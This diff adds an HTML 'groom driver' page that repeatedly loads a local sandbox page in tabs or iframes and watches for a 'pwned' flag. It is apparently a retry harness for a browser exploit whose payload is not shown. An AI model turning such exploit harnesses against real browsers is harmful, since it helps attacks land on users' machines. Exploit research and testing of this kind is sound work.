@@ -1,0 +1,74 @@
+<!doctype html>
+<meta charset=utf-8><title>groom driver</title>
+<style>
+    body {
+        font: 13px/1.4 monospace;
+        margin: 12px
+    }
+
+    button {
+        margin-right: 6px;
+        padding: 4px 10px
+    }
+
+    iframe {
+        width: 420px;
+        height: 120px;
+        border: 1px solid #999;
+        margin-top: 8px
+    }
+
+    pre {
+        max-height: 40vh;
+        overflow: auto
+    }
+</style>
+
+<button id=bwin>window loop</button>
+<button id=bfrm>iframe loop</button>
+<button id=bstop>stop</button>
+<pre id=out></pre>
+<div id=slot></div>
+
+<script>
+    const URL = 'http://127.0.0.1:8080/sbx.html';
+    const GAP = 1500;     // ms per attempt
+    const MAX = 40;
+
+    let timer = null, n = 0, mode = '';
+    const say = m => { out.textContent += m + '\n'; out.scrollTop = 1e9; };
+
+    function stop(msg) { if (timer) clearInterval(timer); timer = null; slot.textContent = ''; if (msg) say(msg); }
+    function start(m) { stop(); localStorage.removeItem('pwned'); n = 0; mode = m; say('--- ' + m + ' ---'); }
+    function won(v) { stop('LANDED on attempt ' + n + '  (' + v + ')'); }
+
+    addEventListener('message', e => { if (String(e.data).indexOf('pwned') === 0) won(e.data); });
+    addEventListener('storage', e => { if (e.key === 'pwned' && e.newValue) won(e.newValue); });
+
+    function tick(fire) {
+        const v = localStorage.getItem('pwned');
+        if (v) return won(v);
+        if (++n > MAX) return stop('gave up after ' + MAX);
+        say(mode + ' ' + n);
+        fire(n);
+    }
+
+    bwin.onclick = () => {
+        start('tab');
+        const fire = i => window.open(URL + '?n=' + i, '_blank', 'noopener');
+        tick(fire); timer = setInterval(() => tick(fire), GAP);
+    };
+
+    bfrm.onclick = () => {
+        start('frame');
+        const fire = i => {
+            slot.textContent = '';                       // drop the previous browsing context
+            const f = document.createElement('iframe');
+            f.src = URL + '?n=' + i;
+            slot.appendChild(f);
+        };
+        tick(fire); timer = setInterval(() => tick(fire), GAP);
+    };
+
+    bstop.onclick = () => stop('stopped');
+</script>
